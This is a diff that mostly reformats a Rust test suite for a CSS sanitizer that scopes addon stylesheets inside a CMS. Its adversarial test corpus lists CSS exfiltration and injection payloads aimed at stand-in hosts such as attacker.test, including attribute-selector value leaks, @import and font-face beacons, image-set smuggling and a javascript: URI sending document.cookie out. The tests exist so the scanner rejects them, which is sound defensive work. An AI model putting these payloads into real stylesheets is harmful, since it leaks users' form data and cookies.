@@ -10,7 +10,11 @@ fn ctx() -> ScanContext {
 #[test]
 fn parses_and_serializes_valid_css() {
     let r = scan(".chrome { color: red; padding: 4px; }", &ctx());
-    assert!(!r.rejected, "valid CSS must not be rejected: {:?}", r.findings);
+    assert!(
+        !r.rejected,
+        "valid CSS must not be rejected: {:?}",
+        r.findings
+    );
     let css = r.scoped_css.expect("scoped css present on success");
     assert!(css.contains("color"), "declarations retained: {css}");
 }
@@ -46,26 +50,51 @@ fn rejects_import() {
 
 #[test]
 fn rejects_external_url_in_background() {
-    let r = scan(".a { background: url('https://evil.example/x.png'); }", &ctx());
-    assert!(reject_rules(&r).contains(&"external-url"), "{:?}", r.findings);
+    let r = scan(
+        ".a { background: url('https://evil.example/x.png'); }",
+        &ctx(),
+    );
+    assert!(
+        reject_rules(&r).contains(&"external-url"),
+        "{:?}",
+        r.findings
+    );
 }
 
 #[test]
 fn rejects_external_url_in_cursor() {
-    let r = scan(".a { cursor: url('https://evil.example/x.cur'), auto; }", &ctx());
-    assert!(reject_rules(&r).contains(&"external-url"), "{:?}", r.findings);
+    let r = scan(
+        ".a { cursor: url('https://evil.example/x.cur'), auto; }",
+        &ctx(),
+    );
+    assert!(
+        reject_rules(&r).contains(&"external-url"),
+        "{:?}",
+        r.findings
+    );
 }
 
 #[test]
 fn rejects_protocol_relative_url() {
     let r = scan(".a { background: url('//evil.example/x.png'); }", &ctx());
-    assert!(reject_rules(&r).contains(&"external-url"), "{:?}", r.findings);
+    assert!(
+        reject_rules(&r).contains(&"external-url"),
+        "{:?}",
+        r.findings
+    );
 }
 
 #[test]
 fn rejects_font_face() {
-    let r = scan("@font-face { font-family: x; src: url('y.woff2'); }", &ctx());
-    assert!(reject_rules(&r).contains(&"no-font-face"), "{:?}", r.findings);
+    let r = scan(
+        "@font-face { font-family: x; src: url('y.woff2'); }",
+        &ctx(),
+    );
+    assert!(
+        reject_rules(&r).contains(&"no-font-face"),
+        "{:?}",
+        r.findings
+    );
 }
 
 #[test]
@@ -81,7 +110,11 @@ fn rejects_external_url_nested_in_media() {
         "@media (min-width: 100px) { .a { background: url('http://x/y.png'); } }",
         &ctx(),
     );
-    assert!(reject_rules(&r).contains(&"external-url"), "nested descent: {:?}", r.findings);
+    assert!(
+        reject_rules(&r).contains(&"external-url"),
+        "nested descent: {:?}",
+        r.findings
+    );
 }
 
 #[test]
@@ -150,7 +183,10 @@ fn scopes_selector_under_slot() {
     let r = scan(".frame { border: 1px solid red; }", &ctx());
     assert!(!r.rejected, "{:?}", r.findings);
     let css = r.scoped_css.unwrap();
-    assert!(css.contains(".sakka-slot-card"), "scope container present: {css}");
+    assert!(
+        css.contains(".sakka-slot-card"),
+        "scope container present: {css}"
+    );
     assert!(css.contains(".frame"), "authored selector retained: {css}");
     // Nothing is emitted as a top-level `.frame` rule — the slot is the root.
     assert!(
@@ -166,7 +202,10 @@ fn scope_escape_selectors_become_inert() {
     let r = scan("body { background: red; } :root { --x: 1; }", &ctx());
     assert!(!r.rejected, "{:?}", r.findings);
     let css = r.scoped_css.unwrap();
-    assert!(css.trim_start().starts_with(".sakka-slot-card"), "rooted at slot: {css}");
+    assert!(
+        css.trim_start().starts_with(".sakka-slot-card"),
+        "rooted at slot: {css}"
+    );
 }
 
 #[test]
@@ -177,8 +216,14 @@ fn keyframes_lifted_to_top_level() {
     );
     assert!(!r.rejected, "{:?}", r.findings);
     let css = r.scoped_css.unwrap();
-    assert!(css.contains("@keyframes"), "keyframes preserved at top level: {css}");
-    assert!(css.contains(".sakka-slot-card"), "animation rule is scoped: {css}");
+    assert!(
+        css.contains("@keyframes"),
+        "keyframes preserved at top level: {css}"
+    );
+    assert!(
+        css.contains(".sakka-slot-card"),
+        "animation rule is scoped: {css}"
+    );
 }
 
 #[test]
@@ -192,7 +237,10 @@ fn keyframes_namespaced_to_addon() {
     let css = r.scoped_css.unwrap();
     // The original bare name must be gone, replaced everywhere by the
     // namespaced form — definition AND reference.
-    assert!(css.contains("test-addon-blink"), "namespaced name present: {css}");
+    assert!(
+        css.contains("test-addon-blink"),
+        "namespaced name present: {css}"
+    );
     assert!(
         css.matches("blink").count() == css.matches("test-addon-blink").count(),
         "every `blink` (definition + animation reference) must be namespaced: {css}",
@@ -206,8 +254,14 @@ fn unrelated_animation_reference_is_left_alone() {
     let r = scan(".x { animation: theme-spin 2s linear infinite; }", &ctx());
     assert!(!r.rejected, "{:?}", r.findings);
     let css = r.scoped_css.unwrap();
-    assert!(css.contains("theme-spin"), "external reference preserved: {css}");
-    assert!(!css.contains("test-addon-theme-spin"), "must not namespace external ref: {css}");
+    assert!(
+        css.contains("theme-spin"),
+        "external reference preserved: {css}"
+    );
+    assert!(
+        !css.contains("test-addon-theme-spin"),
+        "must not namespace external ref: {css}"
+    );
 }
 
 #[test]
@@ -216,7 +270,10 @@ fn scopes_rules_nested_in_media() {
     assert!(!r.rejected, "{:?}", r.findings);
     let css = r.scoped_css.unwrap();
     assert!(css.contains("@media"), "media query retained: {css}");
-    assert!(css.contains(".sakka-slot-card"), "rule inside media is scoped: {css}");
+    assert!(
+        css.contains(".sakka-slot-card"),
+        "rule inside media is scoped: {css}"
+    );
 }
 
 // ── Adversarial corpus — real attack techniques MUST be blocked ─────────────
@@ -227,55 +284,120 @@ fn scopes_rules_nested_in_media() {
 fn adversarial_attacks_are_rejected() {
     let attacks: &[(&str, &str)] = &[
         // Remote-stylesheet load + blind exfiltration.
-        ("import-url",        "@import url('//attacker.test/log');"),
-        ("import-string",     "@import 'https://attacker.test/x.css';"),
-        ("import-uppercase",  "@IMPORT url('//attacker.test/x');"),
+        ("import-url", "@import url('//attacker.test/log');"),
+        ("import-string", "@import 'https://attacker.test/x.css';"),
+        ("import-uppercase", "@IMPORT url('//attacker.test/x');"),
         // Attribute-value exfiltration: leak a form field char by char.
-        ("attr-value-exfil",  "input[value^='a'] { background: url('https://attacker.test/a'); }"),
+        (
+            "attr-value-exfil",
+            "input[value^='a'] { background: url('https://attacker.test/a'); }",
+        ),
         // Font-range text exfiltration.
-        ("font-exfil",        "@font-face { font-family: spy; src: url('https://attacker.test/f.woff2'); }"),
+        (
+            "font-exfil",
+            "@font-face { font-family: spy; src: url('https://attacker.test/f.woff2'); }",
+        ),
         // CSS escape sequence hiding the scheme — the typed parser must decode
         // it (`\68\74\74\70` = "http"); a naive regex would miss this.
-        ("escaped-scheme",    r".x { background: url('\68\74\74\70://attacker.test/x'); }"),
+        (
+            "escaped-scheme",
+            r".x { background: url('\68\74\74\70://attacker.test/x'); }",
+        ),
         // Whitespace obfuscation inside url().
-        ("url-whitespace",    ".x { background: url(   https://attacker.test/x   ); }"),
+        (
+            "url-whitespace",
+            ".x { background: url(   https://attacker.test/x   ); }",
+        ),
         // Case obfuscation of the function + scheme.
-        ("mixedcase-url",     ".x { background: URL('HTTPS://attacker.test/x'); }"),
+        (
+            "mixedcase-url",
+            ".x { background: URL('HTTPS://attacker.test/x'); }",
+        ),
         // Legacy RCE vectors (unparsed/unknown properties carrying a url).
-        ("moz-binding-rce",   ".x { -moz-binding: url('https://attacker.test/x.xml'); }"),
-        ("ie-behavior-rce",   ".x { behavior: url('https://attacker.test/x.htc'); }"),
-        ("ie-expression",     ".x { width: expression(alert(document.cookie)); }"),
+        (
+            "moz-binding-rce",
+            ".x { -moz-binding: url('https://attacker.test/x.xml'); }",
+        ),
+        (
+            "ie-behavior-rce",
+            ".x { behavior: url('https://attacker.test/x.htc'); }",
+        ),
+        (
+            "ie-expression",
+            ".x { width: expression(alert(document.cookie)); }",
+        ),
         // javascript: URI carrying an exfil payload.
-        ("js-uri-cookie",     r#".x { background: url('javascript:fetch("//a.test/"+document.cookie)'); }"#),
+        (
+            "js-uri-cookie",
+            r#".x { background: url('javascript:fetch("//a.test/"+document.cookie)'); }"#,
+        ),
         // External url in every other url-bearing property.
-        ("cursor-url",        ".x { cursor: url('https://attacker.test/c.cur'), auto; }"),
-        ("mask-url",          ".x { mask-image: url('https://attacker.test/m.svg'); }"),
-        ("border-image-url",  ".x { border-image-source: url('https://attacker.test/b.png'); }"),
-        ("list-style-url",    ".x { list-style-image: url('https://attacker.test/l.png'); }"),
+        (
+            "cursor-url",
+            ".x { cursor: url('https://attacker.test/c.cur'), auto; }",
+        ),
+        (
+            "mask-url",
+            ".x { mask-image: url('https://attacker.test/m.svg'); }",
+        ),
+        (
+            "border-image-url",
+            ".x { border-image-source: url('https://attacker.test/b.png'); }",
+        ),
+        (
+            "list-style-url",
+            ".x { list-style-image: url('https://attacker.test/l.png'); }",
+        ),
         // Quoted scheme (belt-and-suspenders must be quote-insensitive).
-        ("quoted-http-bg",    r#".x { background-image: url("http://attacker.test/x.png"); }"#),
+        (
+            "quoted-http-bg",
+            r#".x { background-image: url("http://attacker.test/x.png"); }"#,
+        ),
         // image-set() smuggles an external url past the derived visitor:
         // lightningcss marks the option image `#[skip_type]`, so the auto-walk
         // never descends into it. Covers url(), bare-string, -webkit-, and the
         // attribute-value exfiltration this re-enables, plus mask-image.
-        ("image-set-url",     r#".x { background-image: image-set(url("https://attacker.test/x.png") 1x); }"#),
-        ("image-set-bare",    r#".x { background-image: image-set("https://attacker.test/x.png" 1x); }"#),
-        ("webkit-image-set",  r#".x { background-image: -webkit-image-set(url("https://attacker.test/x.png") 1x); }"#),
-        ("image-set-attr",    r#"input[value^="a"] { background-image: image-set(url("https://attacker.test/a") 1x); }"#),
-        ("mask-image-set",    r#".x { mask-image: image-set(url("https://attacker.test/m.svg") 1x); }"#),
+        (
+            "image-set-url",
+            r#".x { background-image: image-set(url("https://attacker.test/x.png") 1x); }"#,
+        ),
+        (
+            "image-set-bare",
+            r#".x { background-image: image-set("https://attacker.test/x.png" 1x); }"#,
+        ),
+        (
+            "webkit-image-set",
+            r#".x { background-image: -webkit-image-set(url("https://attacker.test/x.png") 1x); }"#,
+        ),
+        (
+            "image-set-attr",
+            r#"input[value^="a"] { background-image: image-set(url("https://attacker.test/a") 1x); }"#,
+        ),
+        (
+            "mask-image-set",
+            r#".x { mask-image: image-set(url("https://attacker.test/m.svg") 1x); }"#,
+        ),
     ];
     let mut not_rejected = Vec::new();
     for (name, css) in attacks {
         let r = scan(css, &ctx());
         // A real attack must be *actively rejected* — not silently stripped.
         // First, never let anything dangerous leak into the output:
-        let emitted = r.scoped_css.clone().unwrap_or_default().to_ascii_lowercase();
+        let emitted = r
+            .scoped_css
+            .clone()
+            .unwrap_or_default()
+            .to_ascii_lowercase();
         let leaked = (emitted.contains("://") && !emitted.contains("data:"))
             || emitted.contains("javascript:")
             || emitted.contains("expression(")
             || emitted.contains("@import")
             || emitted.contains("@font-face");
-        assert!(!leaked, "[{name}] DANGER LEAKED to output: {:?}", r.scoped_css);
+        assert!(
+            !leaked,
+            "[{name}] DANGER LEAKED to output: {:?}",
+            r.scoped_css
+        );
         // Second, it should be rejected with a finding, not quietly dropped:
         if !r.rejected {
             not_rejected.push(format!("[{name}]: {css} → findings={:?}", r.findings));
@@ -299,7 +421,11 @@ fn adversarial_containment_neutralises_cms_reach() {
         ".sakka-editor, .kanri-toolbar { pointer-events: none; }",
     ] {
         let r = scan(css, &ctx());
-        assert!(!r.rejected, "safe css unexpectedly rejected: {css} → {:?}", r.findings);
+        assert!(
+            !r.rejected,
+            "safe css unexpectedly rejected: {css} → {:?}",
+            r.findings
+        );
         let out = r.scoped_css.unwrap();
         assert!(
             out.trim_start().starts_with(".sakka-slot-card"),
@@ -323,7 +449,9 @@ fn rejects_oversized_stylesheet() {
 #[test]
 fn rejects_declaration_flood() {
     // A handful of selectors, but a flood of declarations.
-    let decls: String = (0..MAX_DECLARATIONS + 50).map(|i| format!("--v{i}: {i};")).collect();
+    let decls: String = (0..MAX_DECLARATIONS + 50)
+        .map(|i| format!("--v{i}: {i};"))
+        .collect();
     let css = format!(".a {{ {decls} }}");
     let r = scan(&css, &ctx());
     assert!(r.rejected, "declaration flood must be rejected");
@@ -332,7 +460,9 @@ fn rejects_declaration_flood() {
 
 #[test]
 fn allows_normal_sized_stylesheet() {
-    let css: String = (0..25).map(|i| format!(".s{i} {{ color: red; padding: 1px; }}\n")).collect();
+    let css: String = (0..25)
+        .map(|i| format!(".s{i} {{ color: red; padding: 1px; }}\n"))
+        .collect();
     let r = scan(&css, &ctx());
     assert!(!r.rejected, "normal size must pass: {:?}", r.findings);
 }
@@ -353,9 +483,20 @@ fn warns_on_layout_triggering_animation() {
         ".a { animation: grow 1s; } @keyframes grow { from { width: 0; } to { width: 100px; } }",
         &ctx(),
     );
-    assert!(!r.rejected, "warnings must not block serving: {:?}", r.findings);
-    assert!(warn_rules(&r).contains(&"layout-animation"), "{:?}", r.findings);
-    assert!(r.scoped_css.is_some(), "a warned scan still emits scoped css");
+    assert!(
+        !r.rejected,
+        "warnings must not block serving: {:?}",
+        r.findings
+    );
+    assert!(
+        warn_rules(&r).contains(&"layout-animation"),
+        "{:?}",
+        r.findings
+    );
+    assert!(
+        r.scoped_css.is_some(),
+        "a warned scan still emits scoped css"
+    );
 }
 
 #[test]
@@ -388,7 +529,11 @@ fn warns_on_backdrop_filter() {
 fn warns_on_filter_blur() {
     let r = scan(".x { filter: blur(4px); }", &ctx());
     assert!(!r.rejected, "{:?}", r.findings);
-    assert!(warn_rules(&r).contains(&"heavy-filter"), "filter: blur() must warn: {:?}", r.findings);
+    assert!(
+        warn_rules(&r).contains(&"heavy-filter"),
+        "filter: blur() must warn: {:?}",
+        r.findings
+    );
 }
 
 #[test]
@@ -410,9 +555,16 @@ fn no_warn_on_cheap_filter() {
 
 #[test]
 fn warns_on_many_box_shadows() {
-    let r = scan(".x { box-shadow: 0 0 1px red, 0 0 2px blue, 0 0 3px green; }", &ctx());
+    let r = scan(
+        ".x { box-shadow: 0 0 1px red, 0 0 2px blue, 0 0 3px green; }",
+        &ctx(),
+    );
     assert!(!r.rejected, "{:?}", r.findings);
-    assert!(warn_rules(&r).contains(&"many-shadows"), "3 stacked shadows must warn: {:?}", r.findings);
+    assert!(
+        warn_rules(&r).contains(&"many-shadows"),
+        "3 stacked shadows must warn: {:?}",
+        r.findings
+    );
 }
 
 #[test]
@@ -430,15 +582,26 @@ fn no_warn_on_single_box_shadow() {
 
 #[test]
 fn rejects_fixed_position() {
-    let r = scan(".overlay { position: fixed; inset: 0; z-index: 9999; }", &ctx());
+    let r = scan(
+        ".overlay { position: fixed; inset: 0; z-index: 9999; }",
+        &ctx(),
+    );
     assert!(r.rejected, "{:?}", r.findings);
-    assert!(reject_rules(&r).contains(&"fixed-position"), "{:?}", r.findings);
+    assert!(
+        reject_rules(&r).contains(&"fixed-position"),
+        "{:?}",
+        r.findings
+    );
 }
 
 #[test]
 fn rejects_sticky_position() {
     let r = scan(".bar { position: sticky; top: 0; }", &ctx());
-    assert!(reject_rules(&r).contains(&"fixed-position"), "{:?}", r.findings);
+    assert!(
+        reject_rules(&r).contains(&"fixed-position"),
+        "{:?}",
+        r.findings
+    );
 }
 
 #[test]
@@ -475,11 +638,22 @@ fn dogfood_terminal_effects_pass_clean() {
         .prompt::after { content: "\2588"; animation: blink 1s steps(1) infinite; }
         @keyframes blink { 50% { opacity: 0; } }
     "#;
-    for (name, css) in [("chrome", chrome), ("scanlines", scanlines), ("cursor", cursor)] {
+    for (name, css) in [
+        ("chrome", chrome),
+        ("scanlines", scanlines),
+        ("cursor", cursor),
+    ] {
         let r = scan(css, &ctx());
-        assert!(!r.rejected, "terminal {name} effect must pass clean: {:?}", r.findings);
+        assert!(
+            !r.rejected,
+            "terminal {name} effect must pass clean: {:?}",
+            r.findings
+        );
         let out = r.scoped_css.expect("scoped css emitted");
-        assert!(out.contains(".sakka-slot-card"), "{name} must be scoped: {out}");
+        assert!(
+            out.contains(".sakka-slot-card"),
+            "{name} must be scoped: {out}"
+        );
     }
 }
 
@@ -494,8 +668,16 @@ fn dogfood_malicious_terminal_variant_rejects() {
         }
     "#;
     let r = scan(evil, &ctx());
-    assert!(r.rejected, "malicious terminal variant must reject: {:?}", r.findings);
-    assert!(reject_rules(&r).contains(&"external-url"), "{:?}", r.findings);
+    assert!(
+        r.rejected,
+        "malicious terminal variant must reject: {:?}",
+        r.findings
+    );
+    assert!(
+        reject_rules(&r).contains(&"external-url"),
+        "{:?}",
+        r.findings
+    );
 }
 
 // ── image-set() external-url exfiltration ───────────────────────────────────
@@ -509,22 +691,49 @@ fn image_set_external_url_is_rejected() {
     // plain-`url()` ban otherwise blocks. Every form must reject with
     // `external-url` and nothing may leak to the output.
     let rejects: &[(&str, &str)] = &[
-        ("url-form",     r#"& { background-image: image-set(url("https://attacker.test/beacon.png") 1x); }"#),
-        ("bare-string",  r#"& { background-image: image-set("https://attacker.test/beacon.png" 1x); }"#),
-        ("webkit",       r#"& { background-image: -webkit-image-set(url("https://attacker.test/x") 1x); }"#),
-        ("attr-exfil",   r#"input[value^="a"] { background-image: image-set(url("https://attacker.test/a") 1x); }"#),
-        ("mask-image",   r#"& { mask-image: image-set(url("https://attacker.test/m") 1x); }"#),
+        (
+            "url-form",
+            r#"& { background-image: image-set(url("https://attacker.test/beacon.png") 1x); }"#,
+        ),
+        (
+            "bare-string",
+            r#"& { background-image: image-set("https://attacker.test/beacon.png" 1x); }"#,
+        ),
+        (
+            "webkit",
+            r#"& { background-image: -webkit-image-set(url("https://attacker.test/x") 1x); }"#,
+        ),
+        (
+            "attr-exfil",
+            r#"input[value^="a"] { background-image: image-set(url("https://attacker.test/a") 1x); }"#,
+        ),
+        (
+            "mask-image",
+            r#"& { mask-image: image-set(url("https://attacker.test/m") 1x); }"#,
+        ),
     ];
     for (name, css) in rejects {
         let r = scan(css, &ctx());
-        let emitted = r.scoped_css.clone().unwrap_or_default().to_ascii_lowercase();
+        let emitted = r
+            .scoped_css
+            .clone()
+            .unwrap_or_default()
+            .to_ascii_lowercase();
         assert!(
             !(emitted.contains("://") && !emitted.contains("data:")),
             "[{name}] external url leaked to output: {:?}",
             r.scoped_css,
         );
-        assert!(r.rejected, "[{name}] image-set exfil must reject: {css} → {:?}", r.findings);
-        assert!(reject_rules(&r).contains(&"external-url"), "[{name}] {:?}", r.findings);
+        assert!(
+            r.rejected,
+            "[{name}] image-set exfil must reject: {css} → {:?}",
+            r.findings
+        );
+        assert!(
+            reject_rules(&r).contains(&"external-url"),
+            "[{name}] {:?}",
+            r.findings
+        );
     }
 }
 
@@ -539,7 +748,11 @@ fn image_set_data_uri_and_plain_css_pass() {
     );
     assert!(!ok.rejected, "data: image-set must pass: {:?}", ok.findings);
     let plain = scan("& { color: red; }", &ctx());
-    assert!(!plain.rejected, "plain color must pass: {:?}", plain.findings);
+    assert!(
+        !plain.rejected,
+        "plain color must pass: {:?}",
+        plain.findings
+    );
 }
 
 // ── Sibling-combinator scope escape ─────────────────────────────────────────
@@ -551,13 +764,21 @@ fn rejects_sibling_combinator_scope_escape() {
     // matches other cards and page chrome OUTSIDE the slot. A compound anchor
     // (`&.foo ~ x`) escapes the same way.
     for (name, css) in [
-        ("later-sibling",  "& ~ .sakka-card { display: none }"),
-        ("next-sibling",   "& + .sakka-site-header { opacity: 0 }"),
+        ("later-sibling", "& ~ .sakka-card { display: none }"),
+        ("next-sibling", "& + .sakka-site-header { opacity: 0 }"),
         ("compound-anchor", "&.foo ~ .sakka-card { display: none }"),
     ] {
         let r = scan(css, &ctx());
-        assert!(r.rejected, "[{name}] sibling escape must reject: {css} → {:?}", r.findings);
-        assert!(reject_rules(&r).contains(&"selector-escape"), "[{name}] {:?}", r.findings);
+        assert!(
+            r.rejected,
+            "[{name}] sibling escape must reject: {css} → {:?}",
+            r.findings
+        );
+        assert!(
+            reject_rules(&r).contains(&"selector-escape"),
+            "[{name}] {:?}",
+            r.findings
+        );
     }
 }
 
@@ -566,10 +787,14 @@ fn allows_descendant_and_child_nesting() {
     // Descendant/child nesting is contained under the slot and must stay allowed.
     for (name, css) in [
         ("descendant", "& .inner { color: red }"),
-        ("child",      "& > .child { color: red }"),
+        ("child", "& > .child { color: red }"),
     ] {
         let r = scan(css, &ctx());
-        assert!(!r.rejected, "[{name}] contained nesting must pass: {css} → {:?}", r.findings);
+        assert!(
+            !r.rejected,
+            "[{name}] contained nesting must pass: {css} → {:?}",
+            r.findings
+        );
         let out = r.scoped_css.unwrap();
         assert!(out.contains(".sakka-slot-card"), "[{name}] scoped: {out}");
     }
@@ -581,18 +806,38 @@ fn rejects_sibling_escape_via_group_rules_and_pseudos() {
     // conditional group rule (`&` still binds to `.slot` there) or hidden in a
     // logical pseudo-class (`:is(& ~ .x)` → `:is(.slot ~ .x)`). All must reject.
     for (name, css) in [
-        ("media-nested",    "@media (min-width:1px) { & ~ .sakka-card { display:none } }"),
-        ("supports-nested", "@supports (display:grid) { & ~ .sakka-card { display:none } }"),
-        ("layer-nested",    "@layer x { & ~ .sakka-card { display:none } }"),
-        ("media-in-supports","@supports (display:grid) { @media (min-width:1px) { & + .sakka-card { opacity:0 } } }"),
-        ("is-wrapped",      ":is(& ~ .sakka-card) { display:none }"),
-        ("where-wrapped",   ":where(& ~ .sakka-card) { display:none }"),
-        ("not-wrapped",     ":not(& ~ .sakka-card) { display:none }"),
-        ("is-compound",     ".foo:is(& ~ .sakka-card) { display:none }"),
+        (
+            "media-nested",
+            "@media (min-width:1px) { & ~ .sakka-card { display:none } }",
+        ),
+        (
+            "supports-nested",
+            "@supports (display:grid) { & ~ .sakka-card { display:none } }",
+        ),
+        (
+            "layer-nested",
+            "@layer x { & ~ .sakka-card { display:none } }",
+        ),
+        (
+            "media-in-supports",
+            "@supports (display:grid) { @media (min-width:1px) { & + .sakka-card { opacity:0 } } }",
+        ),
+        ("is-wrapped", ":is(& ~ .sakka-card) { display:none }"),
+        ("where-wrapped", ":where(& ~ .sakka-card) { display:none }"),
+        ("not-wrapped", ":not(& ~ .sakka-card) { display:none }"),
+        ("is-compound", ".foo:is(& ~ .sakka-card) { display:none }"),
     ] {
         let r = scan(css, &ctx());
-        assert!(r.rejected, "[{name}] escape must reject: {css} → {:?}", r.findings);
-        assert!(reject_rules(&r).contains(&"selector-escape"), "[{name}] {:?}", r.findings);
+        assert!(
+            r.rejected,
+            "[{name}] escape must reject: {css} → {:?}",
+            r.findings
+        );
+        assert!(
+            reject_rules(&r).contains(&"selector-escape"),
+            "[{name}] {:?}",
+            r.findings
+        );
     }
 }
 
@@ -601,14 +846,21 @@ fn allows_contained_group_rule_and_pseudo_nesting() {
     // Positive controls — the group-rule / pseudo hardening must not reject
     // legitimate responsive self-styling or contained pseudo usage.
     for (name, css) in [
-        ("media-self",        "@media (min-width:1px) { & { color: red } }"),
-        ("media-descendant",  "@media (min-width:1px) { & .inner { color: red } }"),
-        ("not-simple",        "&:not(.disabled) { color: red }"),
-        ("is-descendant",     "& :is(.a, .b) { color: red }"),
+        ("media-self", "@media (min-width:1px) { & { color: red } }"),
+        (
+            "media-descendant",
+            "@media (min-width:1px) { & .inner { color: red } }",
+        ),
+        ("not-simple", "&:not(.disabled) { color: red }"),
+        ("is-descendant", "& :is(.a, .b) { color: red }"),
         ("sibling-after-descent", "& .a ~ .b { color: red }"),
     ] {
         let r = scan(css, &ctx());
-        assert!(!r.rejected, "[{name}] contained CSS must pass: {css} → {:?}", r.findings);
+        assert!(
+            !r.rejected,
+            "[{name}] contained CSS must pass: {css} → {:?}",
+            r.findings
+        );
     }
 }
 
@@ -621,10 +873,21 @@ fn rejects_string_named_keyframes() {
     // the custom-ident rewrite path — so it collides with a theme's or another
     // addon's `spin`. Fail closed: reject the sheet; no bare global name may leak.
     let r = scan(r#"@keyframes "spin" { to { opacity: 0 } }"#, &ctx());
-    assert!(r.rejected, "string-named keyframes must reject: {:?}", r.findings);
-    assert!(reject_rules(&r).contains(&"string-keyframes"), "{:?}", r.findings);
+    assert!(
+        r.rejected,
+        "string-named keyframes must reject: {:?}",
+        r.findings
+    );
+    assert!(
+        reject_rules(&r).contains(&"string-keyframes"),
+        "{:?}",
+        r.findings
+    );
     let out = r.scoped_css.clone().unwrap_or_default();
-    assert!(!out.contains("spin"), "no bare global keyframe name may leak: {out}");
+    assert!(
+        !out.contains("spin"),
+        "no bare global keyframe name may leak: {out}"
+    );
 }
 
 #[test]
@@ -637,7 +900,10 @@ fn ident_named_keyframes_still_namespaced() {
     );
     assert!(!r.rejected, "{:?}", r.findings);
     let css = r.scoped_css.unwrap();
-    assert!(css.contains("test-addon-spin"), "ident keyframe namespaced: {css}");
+    assert!(
+        css.contains("test-addon-spin"),
+        "ident keyframe namespaced: {css}"
+    );
     assert!(
         css.matches("spin").count() == css.matches("test-addon-spin").count(),
         "every `spin` (definition + reference) must be namespaced: {css}",
